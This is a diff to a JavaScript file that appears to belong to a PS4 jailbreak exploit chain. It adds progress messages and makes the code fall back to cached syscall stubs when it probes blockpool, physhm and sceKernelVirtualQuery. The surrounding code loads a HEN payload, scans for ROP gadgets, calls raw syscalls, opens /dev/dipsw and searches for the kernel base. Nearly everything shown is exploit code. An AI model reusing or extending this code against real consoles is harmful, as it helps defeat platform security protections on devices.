@@ -1141,6 +1141,7 @@ async function attempt(ctx, opts) {
     return false;
   }
   say("[preflight] HEN bin OK (" + preflightHen.length + " bytes, " + henBin + ")");
+  say("[17a] hen-ok " + preflightHen.length + "b -- probe section starting");
 
   const missing = seedStubs();
   if (missing.length) {
@@ -1157,6 +1158,7 @@ async function attempt(ctx, opts) {
     return false;
   }
   say("  pinned to core " + pin.core + " of [" + pin.allowed + "]");
+  say("[17b] pin-ok core=" + pin.core + " -- gadget scan starting");
 
   {
     const m0 = sc(S.mmap, 0, 0x4000, 3, 0x1002, -1, 0);
@@ -1429,8 +1431,9 @@ async function attempt(ctx, opts) {
         // --- run16: blockpool variants 658-670, physhm fix, vmquery fix, /dev/mem ---
 
         // A) blockpool variant syscall scan (move/protect/recreate found in kdump strings)
-        if (_extFound[653] !== undefined) { try {
-          const _bp16open = _lk2.add32(_extFound[653]);
+        const _bp653 = STATE.stubs[653] || (_extFound[653] !== undefined ? _lk2.add32(_extFound[653]) : null);
+        if (_bp653) { try {
+          const _bp16open = _bp653;
           const _bp16names = {658:'bpmove',659:'bpprotect',660:'bptprot',661:'bprecreate',
                               662:'bp662',663:'bp663',664:'bp664',665:'bp665',666:'bp666',
                               667:'bp667',668:'bp668',669:'bp669',670:'bp670'};
@@ -1451,8 +1454,8 @@ async function attempt(ctx, opts) {
         // B) physhm(629) run16 fix
         // prev: struct-based (ptr, 0x200000, 0) types 0-3 all EINVAL
         // try: 1-arg (direct type int), 2-arg (type, size), struct with size in struct[8]
-        if (_extFound[629] !== undefined) { try {
-          const _phsa3 = _lk2.add32(_extFound[629]);
+        const _phsa3 = STATE.stubs[629] || (_extFound[629] !== undefined ? _lk2.add32(_extFound[629]) : null);
+        if (_phsa3) { try {
           // B1: 1-arg: physhm(type) — maybe wrapper takes just type
           let _ph16ok = false;
           for (let _t1 = 0; _t1 <= 7 && !_ph16ok; _t1++) {
@@ -1493,8 +1496,8 @@ async function attempt(ctx, opts) {
         // PS4 sceKernelVirtualQuery(addr, flags, &SceKernelVirtualQueryInfo, infoSize)
         // SceKernelVirtualQueryInfo: 3×ptr(24) + 6×u32(24) + name[32] = ~0x54, padded 0x58
         // prev: passed flags=0x1000 (should be 0), infoSize=0 (should be struct size)
-        if (_extFound[547] !== undefined) { try {
-          const _vqsa3 = _lk2.add32(_extFound[547]);
+        const _vqsa3 = STATE.stubs[547] || (_extFound[547] !== undefined ? _lk2.add32(_extFound[547]) : null);
+        if (_vqsa3) { try {
           let _vq16ok = false;
           for (const _vsz of [0x50, 0x54, 0x58, 0x60]) {
             const _vb = alloc(_vsz + 8); wipe(_vb, _vsz + 8);
@@ -1543,7 +1546,8 @@ async function attempt(ctx, opts) {
     } catch(e) { say("[direct] ext-scan ex: " + e.message); } }
 
 
-// --- APM pre-flight probe ---
+say("[17c] surf-probes-done -- entering apm-preflight");
+  // --- APM pre-flight probe ---
   {
     const cloneFd0 = sc(S.open, cstr("/dev/dipsw").at, 0).i32;
     const cloneFd1 = cloneFd0 < 0 ? sc(S.open, cstr("/dev/dipsw").at, 2).i32 : cloneFd0;
@@ -1964,6 +1968,7 @@ async function attempt(ctx, opts) {
   const shot = shooter(gad);
   const hostPage = plus(libc, HOST.page), hostFree = plus(libc, HOST.free);
 
+  say("[17d] apm-done -- kbase scan starting");
   let kbase = STATE.base;
   if (kbase) {
     say("[1] base " + text(kbase) + ", carried over from this boot");
